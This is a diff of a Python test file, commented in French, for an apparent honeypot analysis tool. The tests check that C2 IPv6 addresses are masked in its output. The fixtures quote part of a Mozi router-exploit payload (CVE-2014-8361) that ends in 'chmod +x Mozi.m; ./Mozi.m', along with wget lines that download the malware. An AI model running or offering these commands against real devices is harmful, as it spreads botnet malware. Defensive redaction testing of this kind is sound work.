@@ -20,7 +20,7 @@ sys.path.insert(0, str(PKG))
 sys.path.insert(0, str(PKG.parents[1] / "common"))
 from secubox_core.auth import require_lecture  # noqa: E402
 
-from sas_banc import bandeau, conversations  # noqa: E402
+from sas_banc import analyste, bandeau, conversations  # noqa: E402
 
 _spec = importlib.util.spec_from_file_location("sas_banc_api_bandeau_4677", PKG / "api" / "main.py")
 main = importlib.util.module_from_spec(_spec)
@@ -37,6 +37,8 @@ REALTEK = (
     "chmod +x Mozi.m; ./Mozi.m`</NewInternalClient>\r\n")
 ANALYSE = {"format": "secubox-sas-banc/analyse/1", "verdict": "🦠 ver de routeurs : 300 cibles/min, 2 exploits",
            "verdict_cles": {"nature": "ver", "emoji": "🦠", "categorie": "routeur"}, "score": 98}
+# Variante dont la charge est tirée d'un C2 en IPv6 (compressée, entre crochets d'URL) : jamais en clair en sortie.
+REALTEK_V6 = REALTEK.replace("185.244.25.171", "[2a01:e0a:abc::1]")
 
 
 def _echange_fichier(dossier: Path, nom: str, recu: str, *, recus=420, envoyes=20, mode="simulateur"):
@@ -172,6 +174,32 @@ def test_signature_inconnue_pas_devinee(tmp_path):
     assert e["exploit"] is None and e["requete"] == "GET /inconnu-xyz HTTP/1.1"
 
 
+def test_exploit_sans_champ_confiance(tmp_path):
+    # Posture sans score : le dict exploit ne porte PAS « confiance » (trop proche d'une note).
+    _passage(tmp_path / ID1)
+    out = bandeau.vivant(tmp_path / ID1, ID1, "pensionnaire", maintenant=0.0)
+    ex = out["c2"][0]["echanges"][0]["exploit"]
+    assert "confiance" not in ex and set(ex) == {"id", "nom", "emoji", "cve", "categorie", "nature"}
+    assert "confiance" not in json.dumps(out)
+
+
+IPV6 = ["fe80::1", "::1", "2a01:e0a:abc::1", "2a01:e0a:1:2:3:4:5:6", "fe80::1%eth0"]
+
+
+@pytest.mark.parametrize("masque", [analyste.masquer, main.masquer])
+def test_masquage_ipv6_toutes_formes(masque):
+    # Toutes les formes IPv6 (compressées, zone, entre crochets d'URL) sont masquées — module ET route.
+    for ip in IPV6:
+        out = masque("wget http://[%s]/Mozi.m dest=%s end" % (ip, ip))
+        assert ip not in out and "<ip>" in out, ip
+    assert "2a01::1" not in masque("http://[2a01::1]:8080/x")        # forme bracketée avec port
+    # Anti-régression : un mot hex sans « :: », un sha, une heure et un « std::string » ne sont PAS altérés.
+    assert masque("deadbeef cafe f00d") == "deadbeef cafe f00d"
+    assert masque("a" * 64) == "a" * 64
+    assert masque("12:34:56") == "12:34:56"
+    assert "std::string" in masque("appel std::string ok")
+
+
 # ------------------------------------------------------------------ route GET /pensionnaire/vivant
 @pytest.fixture
 def api(tmp_path, monkeypatch):
@@ -218,3 +246,14 @@ def test_route_repli_dernier_c2_vivant(api):
     g = j["c2"][0]
     assert g["echanges"][0]["exploit"]["cve"] == ["CVE-2014-8361"]
     assert g["charges"][0]["collectee"] is True and g["charges"][0]["nom"] == "Mozi.m"
+
+
+def test_route_masque_ipv6_du_c2(api):
+    # Charge tirée d'un C2 IPv6 compressé entre crochets : l'adresse ne fuit JAMAIS en clair dans la sortie de la route.
+    c, tmp = api
+    d = tmp / "passages" / ID1
+    _passage(d, avec_echange=False)
+    _echange_fichier(d, "001-1.2.3.4_52869.echange.json", REALTEK_V6)
+    (tmp / "pensionnaire.json").write_text(json.dumps({"passage": ID1, "depuis": "2026-12-11T08:05:00Z"}))
+    texte = json.dumps(c.get("/pensionnaire/vivant").json())
+    assert "2a01:e0a:abc::1" not in texte and "2a01" not in texte and "<ip>" in texte
